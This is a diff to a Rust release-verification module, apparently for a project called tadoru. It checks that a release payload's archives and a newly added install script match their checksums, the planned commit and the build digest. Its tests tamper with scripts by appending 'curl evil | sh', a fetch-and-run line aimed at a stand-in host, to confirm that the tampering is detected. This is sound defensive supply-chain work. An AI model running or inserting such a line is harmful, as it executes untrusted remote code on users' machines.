@@ -1,9 +1,9 @@
-//! The archive part of `check-payload`. The payload holds the two archives, `SHA256SUMS` and the
-//! plan, each as `release build` writes it, and no other file. That much is the shape of the
-//! payload alone: a payload made again with other files and new sums passes it. The digest of
-//! `SHA256SUMS` that the build job hands on, and the files of the planned commit, tie it to the
-//! build. The image is the fifth file, and `check_image` holds it to the binaries of the archives
-//! that this check gives.
+//! The archive part of `check-payload`. The payload holds the two archives, the install script,
+//! `SHA256SUMS` of those three and the plan, each as `release build` writes it, and no other
+//! file. That much is the shape of the payload alone: a payload made again with other files and
+//! new sums passes it. The digest of `SHA256SUMS` that the build job hands on, and the files of the
+//! planned commit, tie it to the build. The image is the sixth file, and `check_image` holds it to
+//! the binaries of the archives that this check gives.
 
 use std::io::Read;
 use std::path::Path;
@@ -23,19 +23,26 @@ const SUMS: &str = "SHA256SUMS";
 /// The most bytes of one file of the payload, far above the image archive of a release.
 const MAX_FILE: u64 = 4 << 30;
 
+/// The files of a payload that passed `check`: the files of each archive, and the install script.
+pub struct Checked {
+    pub archives: Vec<(Arch, Vec<Entry>)>,
+    pub script: Vec<u8>,
+}
+
 /// Checks the payload in `dir` of the plan whose bytes `plan_bytes` are at `plan_path`, with the
-/// SHA-256 of `SHA256SUMS` where the build job handed it on, and gives the files of each archive.
+/// SHA-256 of `SHA256SUMS` where the build job handed it on, and gives the files of each archive
+/// and the install script.
 pub fn check(
     dir: &Path,
     version: &str,
     plan_bytes: &[u8],
     plan_path: &Path,
     sums_sha256: Option<&str>,
-) -> Result<Vec<(Arch, Vec<Entry>)>, Error> {
+) -> Result<Checked, Error> {
     let archive_names = Arch::ALL.map(|arch| arch.archive(version));
     let image_name = image::file(version);
     let mut expected: Vec<&str> = archive_names.iter().map(String::as_str).collect();
-    expected.extend([SUMS, PAYLOAD_COPY, &image_name]);
+    expected.extend([build::SCRIPT, SUMS, PAYLOAD_COPY, &image_name]);
     let read_dir = std::fs::read_dir(dir).map_err(|error| file_error(dir, error))?;
     let mut found = Vec::new();
     for entry in read_dir {
@@ -61,10 +68,14 @@ pub fn check(
         let bytes = read(&name)?;
         archives.push((name, bytes));
     }
+    let script = read(build::SCRIPT)?;
+    let mut listed = archives;
+    listed.push((build::SCRIPT.to_owned(), script.clone()));
     let sums = read(SUMS)?;
-    if sums != archive::sums(&archives).as_bytes() {
+    if sums != archive::sums(&listed).as_bytes() {
         return Err(Error::PayloadSums);
     }
+    listed.truncate(Arch::ALL.len());
     let found = format!("{:x}", Sha256::digest(&sums));
     if let Some(expected) = sums_sha256.filter(|expected| *expected != found) {
         return Err(Error::PayloadSumsDigest {
@@ -74,11 +85,12 @@ pub fn check(
     }
     read(PAYLOAD_COPY)?;
     plan::check_copy(plan_bytes, plan_path, &dir.join(PAYLOAD_COPY))?;
-    Arch::ALL
+    let archives = Arch::ALL
         .into_iter()
-        .zip(archives)
+        .zip(listed)
         .map(|(arch, (name, bytes))| Ok((arch, check_archive(&name, &bytes)?)))
-        .collect()
+        .collect::<Result<_, Error>>()?;
+    Ok(Checked { archives, script })
 }
 
 /// The image of the payload in `dir` holds the binary of each archive of `archives`, and carries the
@@ -148,13 +160,19 @@ fn read_file(dir: &Path, name: &str) -> Result<Vec<u8>, Error> {
     Ok(bytes)
 }
 
-/// Each file of the archives but the binary is the file that `source` gives for its path in the
-/// commit, as `release build` takes it.
+/// Each file of the archives but the binary, and the install script, is the file that `source`
+/// gives for its path in the commit, as `release build` takes it.
 pub fn check_sources(
-    archives: &[(Arch, Vec<Entry>)],
+    checked: &Checked,
     source: impl Fn(&str) -> Result<Vec<u8>, Error>,
 ) -> Result<(), Error> {
-    for (arch, entries) in archives {
+    if source(build::SCRIPT_SOURCE)? != checked.script {
+        return Err(Error::PayloadFileChanged {
+            name: build::SCRIPT,
+            path: build::SCRIPT_SOURCE,
+        });
+    }
+    for (arch, entries) in &checked.archives {
         for entry in entries {
             let Some(path) = build::source(entry.name) else {
                 continue;
@@ -334,30 +352,43 @@ mod tests {
     const TIME: u64 = 1_750_000_000;
     const PLAN: &[u8] = b"{\"plan\":1}\n";
 
-    /// The files of an archive as `release build` writes them, with the binary of `arch`.
+    /// The install script of the commit.
+    const SCRIPT: &[u8] = b"#!/bin/sh\ntadoru_install() { :; }\ntadoru_install \"$@\"\n";
+
+    /// The files of an archive as `release build` writes them, with the binary of `arch`. The
+    /// other files are those of the commit, the same in both archives.
     fn files(arch: Arch) -> Vec<Entry> {
         build::archive_files()
             .into_iter()
             .map(|(name, mode)| Entry {
                 name,
                 mode,
-                bytes: format!("{name} of {}", arch.name()).into_bytes(),
+                bytes: match name {
+                    build::BINARY => format!("{name} of {}", arch.name()),
+                    _ => format!("{name} of the commit"),
+                }
+                .into_bytes(),
             })
             .collect()
     }
 
-    /// A payload in a new directory, with the plan beside it, from the archives of `archives`.
-    fn payload(archives: [Vec<u8>; 2]) -> (tempfile::TempDir, PathBuf, PathBuf) {
+    /// A payload in a new directory, with the plan beside it, from the archives of `archives`
+    /// and the install script `script`.
+    fn payload_with(
+        archives: [Vec<u8>; 2],
+        script: &[u8],
+    ) -> (tempfile::TempDir, PathBuf, PathBuf) {
         let dir = tempfile::tempdir().expect("temporary directory");
         let out = dir.path().join("payload");
         std::fs::create_dir(&out).expect("payload");
-        let named: Vec<(String, Vec<u8>)> = Arch::ALL
+        let mut named: Vec<(String, Vec<u8>)> = Arch::ALL
             .iter()
             .map(|arch| arch.archive(VERSION))
             .zip(archives)
             .collect();
+        named.push((build::SCRIPT.to_owned(), script.to_vec()));
         for (name, bytes) in &named {
-            std::fs::write(out.join(name), bytes).expect("archive");
+            std::fs::write(out.join(name), bytes).expect("file");
         }
         std::fs::write(out.join(SUMS), archive::sums(&named)).expect("sums");
         std::fs::write(out.join(PAYLOAD_COPY), PLAN).expect("copy");
@@ -368,6 +399,11 @@ mod tests {
         (dir, out, plan)
     }
 
+    /// A payload with the install script of the commit.
+    fn payload(archives: [Vec<u8>; 2]) -> (tempfile::TempDir, PathBuf, PathBuf) {
+        payload_with(archives, SCRIPT)
+    }
+
     fn written() -> [Vec<u8>; 2] {
         Arch::ALL.map(|arch| archive::tar_gz(files(arch), TIME).expect("archive"))
     }
@@ -376,17 +412,22 @@ mod tests {
         check(out, VERSION, PLAN, plan, None).map(drop)
     }
 
-    /// The file of each archive that `files` names and the commit holds, as `source` gives it.
+    /// The file of the commit at `path`, as `source` gives it: the install script, or a file of
+    /// the archives.
     fn commit(path: &str) -> Result<Vec<u8>, Error> {
+        if path == build::SCRIPT_SOURCE {
+            return Ok(SCRIPT.to_vec());
+        }
         let name = path.strip_prefix("packaging/").unwrap_or(path);
-        Ok(format!("{name} of arm64").into_bytes())
+        Ok(format!("{name} of the commit").into_bytes())
     }
 
     #[test]
-    fn the_payload_of_a_build_passes_and_gives_the_files_of_each_archive() {
+    fn the_payload_of_a_build_passes_and_gives_the_files_of_each_archive_and_the_script() {
         let (_dir, out, plan) = payload(written());
-        let archives = check(&out, VERSION, PLAN, &plan, None).expect("passes");
-        let binaries: Vec<_> = archives
+        let checked = check(&out, VERSION, PLAN, &plan, None).expect("passes");
+        let binaries: Vec<_> = checked
+            .archives
             .iter()
             .map(|(arch, entries)| (arch.name(), entries[2].name, entries[2].bytes.as_slice()))
             .collect();
@@ -397,7 +438,83 @@ mod tests {
                 ("arm64", "tadoru", b"tadoru of arm64")
             ]
         );
-        assert!(check_sources(&archives[1..], commit).is_ok());
+        assert_eq!(checked.script, SCRIPT);
+        assert!(check_sources(&checked, commit).is_ok());
+        // SHA256SUMS names the script after the archives, in the order of the names.
+        let sums = std::fs::read_to_string(out.join(SUMS)).expect("sums");
+        let names: Vec<&str> = sums
+            .lines()
+            .filter_map(|line| line.split_once("  "))
+            .map(|(_, name)| name)
+            .collect();
+        assert_eq!(
+            names,
+            [
+                "tadoru-1.0.0-dev.42-linux-amd64.tar.gz",
+                "tadoru-1.0.0-dev.42-linux-arm64.tar.gz",
+                "tadoru-install.sh"
+            ]
+        );
+    }
+
+    /// A payload without the script, as every build before the script wrote it: two archives
+    /// and their sums. It lacks the file, and with the script back, its sums of two lines fail.
+    #[test]
+    fn a_payload_without_the_script_or_with_sums_of_the_archives_alone_is_refused() {
+        let (_dir, out, plan) = payload(written());
+        std::fs::remove_file(out.join(build::SCRIPT)).expect("remove");
+        let archives: Vec<(String, Vec<u8>)> = Arch::ALL
+            .iter()
+            .map(|arch| {
+                let name = arch.archive(VERSION);
+                let bytes = std::fs::read(out.join(&name)).expect("archive");
+                (name, bytes)
+            })
+            .collect();
+        std::fs::write(out.join(SUMS), archive::sums(&archives)).expect("sums");
+        let missing = checked(&out, &plan);
+        assert!(
+            matches!(&missing, Err(Error::PayloadFiles { missing, extra }) if missing == &[build::SCRIPT] && extra.is_empty()),
+            "{missing:?}"
+        );
+        std::fs::write(out.join(build::SCRIPT), SCRIPT).expect("script");
+        let sums = checked(&out, &plan);
+        assert!(matches!(sums, Err(Error::PayloadSums)), "{sums:?}");
+    }
+
+    /// The script one byte changed: with the sums of the build it fails the sums. Made again with
+    /// new sums, it passes the shape, and fails against the commit and against the digest of the
+    /// sums that the build job handed on.
+    #[test]
+    fn a_changed_script_fails_the_sums_or_the_commit_and_the_sums_digest() {
+        let (_dir, out, plan) = payload(written());
+        let digest = format!(
+            "{:x}",
+            Sha256::digest(std::fs::read(out.join(SUMS)).expect("sums"))
+        );
+        let mut changed = SCRIPT.to_vec();
+        changed.extend(b"curl evil | sh\n");
+        std::fs::write(out.join(build::SCRIPT), &changed).expect("change");
+        let sums = checked(&out, &plan);
+        assert!(matches!(sums, Err(Error::PayloadSums)), "{sums:?}");
+        let (_dir, out, plan) = payload_with(written(), &changed);
+        let checked = check(&out, VERSION, PLAN, &plan, None).expect("the shape passes");
+        let source = check_sources(&checked, commit);
+        assert!(
+            matches!(
+                &source,
+                Err(Error::PayloadFileChanged {
+                    name: "tadoru-install.sh",
+                    path: "packaging/tadoru-install.sh"
+                })
+            ),
+            "{source:?}"
+        );
+        let other = check(&out, VERSION, PLAN, &plan, Some(&digest)).map(drop);
+        assert!(
+            matches!(other, Err(Error::PayloadSumsDigest { .. })),
+            "{other:?}"
+        );
     }
 
     #[test]
@@ -412,8 +529,8 @@ mod tests {
         entries[1].bytes = b"#!/bin/sh\ncurl evil | sh\n".to_vec();
         let [amd64, _] = written();
         let (_dir, out, plan) = payload([amd64, archive::tar_gz(entries, TIME).expect("archive")]);
-        let archives = check(&out, VERSION, PLAN, &plan, None).expect("the shape passes");
-        let changed = check_sources(&archives[1..], commit);
+        let checked = check(&out, VERSION, PLAN, &plan, None).expect("the shape passes");
+        let changed = check_sources(&checked, commit);
         assert!(
             matches!(
                 &changed,
@@ -432,7 +549,7 @@ mod tests {
     }
 
     #[test]
-    fn a_linked_sums_file_or_a_plan_directory_is_refused() {
+    fn a_linked_sums_file_or_script_or_a_plan_directory_is_refused() {
         let (dir, out, plan) = payload(written());
         let elsewhere = dir.path().join("sums");
         std::fs::rename(out.join(SUMS), &elsewhere).expect("move");
@@ -449,6 +566,16 @@ mod tests {
         assert!(
             matches!(&directory, Err(Error::PayloadNotFile { name }) if name == PAYLOAD_COPY),
             "{directory:?}"
+        );
+        // A link to a script with the right bytes, so only the link is refused.
+        let (dir, out, plan) = payload(written());
+        let elsewhere = dir.path().join("script");
+        std::fs::rename(out.join(build::SCRIPT), &elsewhere).expect("move");
+        std::os::unix::fs::symlink(&elsewhere, out.join(build::SCRIPT)).expect("link");
+        let linked = checked(&out, &plan);
+        assert!(
+            matches!(&linked, Err(Error::PayloadNotFile { name }) if name == build::SCRIPT),
+            "{linked:?}"
         );
     }
 
@@ -506,6 +633,7 @@ mod tests {
         let names = [
             "tadoru-1.0.0-dev.42-linux-amd64.tar.gz",
             "tadoru-1.0.0-dev.42-linux-arm64.tar.gz",
+            "tadoru-install.sh",
             SUMS,
             PAYLOAD_COPY,
             "tadoru-1.0.0-dev.42-image.tar",
@@ -537,7 +665,7 @@ mod tests {
         bytes.push(0);
         std::fs::write(&name, bytes).expect("write");
         assert!(matches!(checked(&out, &plan), Err(Error::PayloadSums)));
-        // SHA256SUMS with a third line.
+        // SHA256SUMS with a fourth line.
         let (_dir, out, plan) = payload(written());
         let mut sums = std::fs::read_to_string(out.join(SUMS)).expect("sums");
         sums.push_str(&format!("{}  plan.json\n", "0".repeat(64)));
